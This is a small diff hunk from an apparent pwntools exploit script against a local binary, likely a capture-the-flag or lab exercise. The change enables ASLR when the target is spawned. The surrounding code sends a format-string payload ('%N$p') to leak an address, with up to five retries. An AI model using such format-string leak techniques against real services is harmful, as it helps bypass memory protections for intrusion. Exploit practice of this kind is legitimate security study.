@@ -37,7 +37,7 @@ def run() -> bool:
     elf = ELF(binary(BIN), checksec=False)
 
     for attempt in range(1, 6):
-        io = spawn(BIN)
+        io = spawn(BIN, no_aslr=False)
         io.sendline(b"%" + str(MAIN_IDX).encode() + b"$p")
         line = io.recvline(timeout=3).decode(errors="replace").strip()
         try:
